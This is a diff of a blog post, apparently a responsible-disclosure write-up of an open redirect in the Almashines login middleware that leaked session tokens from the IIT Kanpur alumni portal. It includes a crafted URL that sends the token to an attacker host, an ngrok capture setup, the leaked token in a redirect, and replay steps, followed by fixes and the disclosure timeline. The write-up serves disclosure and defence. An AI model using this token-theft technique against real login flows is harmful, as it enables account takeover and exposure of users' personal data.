@@ -36,13 +36,11 @@
         </header>
 
         <section class="body prose">
-          <p>This is a write-up of an open redirect in Almashines that let anyone take over accounts on the IIT Kanpur alumni portal.</p>
+          <p>This is a write-up of an open redirect in Almashines that let anyone take over accounts on the IIT Kanpur alumni portal with one link.</p>
 
-          <p>Almashines is SaaS middleware that institutions use so they don't have to build their own social login. An alumni portal points at Almashines with a client identifier, Almashines handles the Google side, and then hands back a session token the portal understands.</p>
+          <p>Almashines is SaaS middleware that institutions use so they don't have to build their own social login. Instead of every alumni portal or college site writing its own Google OAuth integration, they point at Almashines with a client identifier; Almashines handles the Google side and hands back a session token the consuming app understands. The IIT Kanpur alumni portal at <code>portal.iitkalumni.org</code> was one of those consumers, an AngularJS single-page app talking to a PHP backend that in turn talked to Almashines.</p>
 
-          <p>The IIT Kanpur alumni portal at <code>portal.iitkalumni.org</code> was one of those consumers: an AngularJS single-page app talking to a PHP backend, which in turn talked to Almashines.</p>
-
-          <p>To be clear up front: Google did exactly what it's supposed to do here. The bug lived in the Almashines middleware, in how it let the calling app supply a post-login destination with no validation or signature. It only makes sense once you see how the flow is built, so let's walk through it.</p>
+          <p>Google did exactly what it's supposed to do here. The problem lived entirely in the Almashines middleware, and in the way the consuming app was allowed to supply its own post-login redirect destination with no validation or signature on it. That only makes sense once you see how the flow is put together, so let's walk through it.</p>
 
           <h2>Recon</h2>
 
@@ -59,9 +57,9 @@ window.webClientId = {
 };
 </code></pre>
 
-          <p>That alone makes mapping things easy. It's also usually a sign that the rest of the client-side assumptions are just as relaxed. 🤔</p>
+          <p>That alone makes mapping the attack surface easy, and it's usually a sign that the rest of the client-side assumptions are just as relaxed 🤔</p>
 
-          <p>When a user clicks social login, the SPA calls the PHP backend and gets back a fully built URL pointing at Almashines:</p>
+          <p>When you click social login, the SPA calls into the PHP backend and gets back a fully built URL pointing at Almashines:</p>
 
           <pre><code>POST /api/institutes/getSocialSignupUrls/1
 
@@ -71,112 +69,92 @@ window.webClientId = {
 }
 </code></pre>
 
-          <p>Note the <code>od_base</code> parameter. It tells the middleware where to send the user, along with the freshly minted session token, once Google auth completes.</p>
+          <p>Note <code>od_base</code>. It tells the middleware where to send the user, along with the freshly minted session token, once Google auth completes. And it's coming from the client, so does anything on the server actually check it?</p>
 
-          <p>It comes from the client. Does anything on the server check it?</p>
+          <h2>Reproduction</h2>
 
-          <h2>Investigation</h2>
-
-          <p>I started by checking whether any validation existed at all, and pointed <code>od_base</code> at a raw IP:</p>
+          <p>I started by testing whether there was any validation at all, and pointed <code>od_base</code> at a raw attacker IP:</p>
 
           <pre><code>https://www.almashines.com/social_signup/odenr?source=google&cid=785&od_base=http%3A%2F%2F146.196.36.124%2Fsteal%3F
 </code></pre>
 
-          <p>After the Google callback, the attacker IP was already concatenated into the OAuth <code>state</code> parameter.</p>
+          <p>After the Google callback, the <code>state</code> parameter already had the attacker IP concatenated into it. So the middleware takes the untrusted <code>od_base</code> value and stuffs it straight into the OAuth state and redirect logic, with no allowlist, no signature check and no binding to the tenant (<code>cid</code>) that started the flow.</p>
 
-          <p>So the middleware takes the untrusted <code>od_base</code> value and stuffs it straight into the state and redirect logic. No allowlist, no signature, no check that it belongs to the tenant (<code>cid</code>) that started the flow.</p>
-
-          <p>For a real capture we need an HTTPS endpoint, because browsers block the HTTP redirect under HSTS. The usual setup is enough:</p>
+          <p>For a real capture I needed an HTTPS endpoint, since browsers block the HTTP redirect under HSTS. The usual setup was enough:</p>
 
           <pre><code>python3 -m http.server 8080
 ngrok http 8080
 </code></pre>
 
-          <p>I put the ngrok HTTPS URL in <code>od_base</code>, with a trailing <code>?</code> so the token would land cleanly as a query parameter, and went through the login.</p>
-
-          <p>Almashines answered the Google callback with a 302 straight to my host:</p>
+          <p>Then I put the ngrok HTTPS URL in <code>od_base</code> (with a trailing <code>?</code> so the token would land cleanly as a query parameter) and went through the login. Almashines answered the Google callback with a 302 straight to my host:</p>
 
           <pre><code>HTTP/1.1 302 Found
 Location: https://dislike-pacify-agreeable.ngrok-free.dev/steal?social_signup/resp2dm?enc=bdc413cd026d140626e8e27671cb998bec09a51c20f1ffc90da0f80104d473c1ce5c1bf1cdd1e0767c20f700347a39910a4a172ccb6f92dc6de6b282043d1ffa1197a773f97f7cdbbcab7ef2838f95ccdd27451ca35707f213182d1156fc9f94cb3f83c625fc5b7028a5ec6a05489549f9f71e03f05199d780c4ea7519d289bb
 </code></pre>
 
-          <p>And the Python server caught it immediately:</p>
+          <p>and the Python server caught the request immediately:</p>
 
           <pre><code>127.0.0.1 - - [14/Jun/2026 09:38:31] "GET /steal?social_signup/resp2dm?enc=bdc413cd026d140626e8e27671cb998bec09a51c20f1ffc90da0f80104d473c1ce5c1bf1cdd1e0767c20f700347a39910a4a172ccb6f92dc6de6b282043d1ffa1197a773f97f7cdbbcab7ef2838f95ccdd27451ca35707f213182d1156fc9f94cb3f83c625fc5b7028a5ec6a05489549f9f71e03f05199d780c4ea7519d289bb HTTP/1.1" 404 -
 </code></pre>
 
-          <p>The 404 is expected. All that matters is that the <code>enc</code> token left the trusted domain in the request line.</p>
-
-          <p>Here's the 302 in the network tab, with the token visible in the <code>Location</code> header:</p>
+          <p>The 404 is expected; all that mattered was that the <code>enc</code> token had left the trusted domain in the request line. Here's the same thing in the network tab, the 302 leaving with the token in <code>Location</code>,</p>
 
           <figure>
             <img src="../assets/almashine-netlog.png" alt="browser network tab showing the 302 redirect carrying the enc token" />
             <figcaption>the redirect response with the enc token visible to the attacker host.</figcaption>
           </figure>
 
-          <p>And the same token arriving at the local server:</p>
+          <p>and arriving at the local server:</p>
 
           <figure>
             <img src="../assets/almashine-serverlog.png" alt="python http server log capturing the token in the request path" />
             <figcaption>local server log proving the enc value left the trusted domain.</figcaption>
           </figure>
 
-          <p>With the <code>enc</code> value in hand, replaying it on the real portal was straightforward. You drop it into <code>localStorage</code> (or whichever key the Angular app expects), and the portal treats you as the victim.</p>
+          <p>With the <code>enc</code> value in hand, replaying it on the real portal was straightforward. You drop it into <code>localStorage</code> (or whatever key the Angular app expects) and the portal treats you as the victim.</p>
 
-          <h2>The attack</h2>
+          <h2>How an attack would go</h2>
 
-          <p>Put together, it looks like this. You craft a login link with your own server in <code>od_base</code> and send it to someone.</p>
+          <p>You craft a login link with your own server in <code>od_base</code> and send it to someone. They click it and go through the normal Google consent screen; Almashines gets the code from Google, mints its <code>enc</code> session token for the alumni portal, and then blindly 302s to your server with the token in the query string. Your listener picks it up and you're in.</p>
 
-          <p>They click it and go through the normal Google consent screen. Almashines gets the code from Google, mints its <code>enc</code> session token for the alumni portal, and 302s to your server with the token in the query string.</p>
-
-          <p>What about MFA? It doesn't help. The token is minted after Google has already succeeded.</p>
+          <p>MFA on the Google side doesn't help either, because the session token is minted after Google has already succeeded.</p>
 
           <h2>Impact</h2>
 
-          <p>Any user who clicked the link would have their account taken over.</p>
+          <p>Anyone who could be tricked into clicking the link would have their account fully taken over, and the portal holds real personal data for IIT Kanpur alumni: employment history, phone numbers, addresses and educational records. Since it's the official alumni association site, people naturally trust a "Login with Google" link that seems to come from their college network. It also scales to as many people as you can get the link in front of, through phishing or plain email.</p>
 
-          <p>The portal holds real personal data for IIT Kanpur alumni: employment history, phone numbers, addresses and educational records. And since it's the official alumni association site, people naturally trust a "Login with Google" link that seems to come from their college.</p>
-
-          <p>It also scales. Anyone who can get links in front of alumni (phishing, email) can repeat it per victim.</p>
-
-          <p>The CVSS v3.1 base score is 9.1 (critical), CWE-601: an open redirect leading to session token leakage and account takeover.</p>
-
-          <p>The root cause is in the design. A multi-tenant auth service accepted a completely caller-controlled destination for the session token, and never checked that the destination belonged to the tenant that started the flow. The SPA and PHP backend just built and exposed the URL containing it.</p>
+          <p>The CVSS v3.1 base score is 9.1 (critical), filed as CWE-601, an open redirect leading to session token leakage and account takeover. The root cause is in the design: a multi-tenant auth service was accepting a completely caller-controlled destination for the session token, without ever checking that the destination belonged to the tenant (the <code>cid</code>) that started the flow. The SPA and PHP backend just built and exposed the URL containing it.</p>
 
           <h2>Fix</h2>
 
-          <p>The post-auth destination (<code>od_base</code>, or whatever the parameter is called) has to be validated server-side, against a strict allowlist keyed to the <code>cid</code>. Neither the client nor someone replaying the initiation should be able to make the middleware 302 a fresh <code>enc</code> token to an arbitrary origin.</p>
+          <p>The post-auth destination (<code>od_base</code>, or whatever the parameter ends up being called) has to be validated server-side against a strict allowlist keyed to the <code>cid</code>. Neither the client nor someone replaying the initiation should be able to make the middleware 302 a fresh <code>enc</code> token to an arbitrary origin.</p>
 
-          <p>Better still, don't let the caller choose the destination at all. Record the return target server-side when the flow starts, bound to that session or to a short-lived signed value, and only allow the final redirect to go there.</p>
-
-          <p>If the SaaS model really does need dynamic targets per customer, the legitimate backend should sign the parameter when it generates the signup URL, and Almashines should verify the signature before issuing the redirect.</p>
-
-          <p>Binding the <code>enc</code> token to the portal's origin would also stop simple replay from an attacker's host.</p>
+          <p>Better still, don't let the caller choose the destination at all. Record the intended return target server-side when the flow starts, bound to that session or to a short-lived signed value, and only let the final redirect carrying the token go there. If the SaaS model really does need dynamic targets per customer, the legitimate backend should sign the parameter when it generates the signup URL, and Almashines should verify that signature before it issues the redirect. Binding the <code>enc</code> token to the portal's origin would also stop simple replay from an attacker's host.</p>
 
           <h2>Disclosure</h2>
 
-          <p>I sent the report on June 14 with full details and PoC steps:</p>
+          <p>I sent the report on June 14, with full details and PoC steps,</p>
 
           <figure>
             <img src="../assets/almashine-email.png" alt="disclosure email sent to alumni office and almashines contact" />
             <figcaption>report sent june 14 with full details and poc steps.</figcaption>
           </figure>
 
-          <p>On June 17 I got an email from Amey Karkare at the IIT Kanpur alumni office. The report had gone to Almashines and they had already fixed it, within a day.</p>
+          <p>and on June 17 I got an email from Amey Karkare at the IIT Kanpur alumni office. The report had gone to Almashines and they'd already fixed it; the whole thing was looked at and sorted within a day.</p>
 
           <figure>
             <img src="../assets/acknowledgementEmail.png" alt="acknowledgement email from iit kanpur dean confirming remediation by almashines" />
           </figure>
 
-          <p>Their incident report spells out what they checked and the steps they took after. It also says nobody had used the bug before it was closed.</p>
+          <p>Their incident report spells out what they checked and the steps they took afterwards, and says nobody had used the bug before they closed it off.</p>
 
           <figure>
             <img src="../assets/partOfConfidentialReport.png" alt="part of the confidential incident report from almashines showing status resolved" />
           </figure>
 
-          <p>It was nice to see the Almashines team and the alumni office jump on this so fast. 🙏</p>
+          <p>Nice to see the Almashines team and the alumni office jump on this so fast 🙏</p>
 
-          <p class="note">The full report went to contact@almashines.com, alumni_office@iitk.ac.in and dora@iitk.ac.in on 14 June 2026. It included the client IDs leaked from the SPA HTML, the malicious initiation URLs, the polluted state parameter on the Google callback, the 302 <code>Location</code> header carrying the <code>enc</code> token, the server logs showing the exfiltration, and the full reproduction steps.</p>
+          <p class="note">The full report went to contact@almashines.com, alumni_office@iitk.ac.in and dora@iitk.ac.in on 14 June 2026. It included the client IDs leaked from the SPA HTML, the malicious initiation URLs, the polluted state parameter on the Google callback, the 302 <code>Location</code> header carrying the <code>enc</code> token, the server logs showing the exfiltration, and the complete reproduction steps.</p>
         </section>
         <p class="end-mark" aria-hidden="true">&#8718;</p>
         <nav class="post-nav" aria-label="more posts">
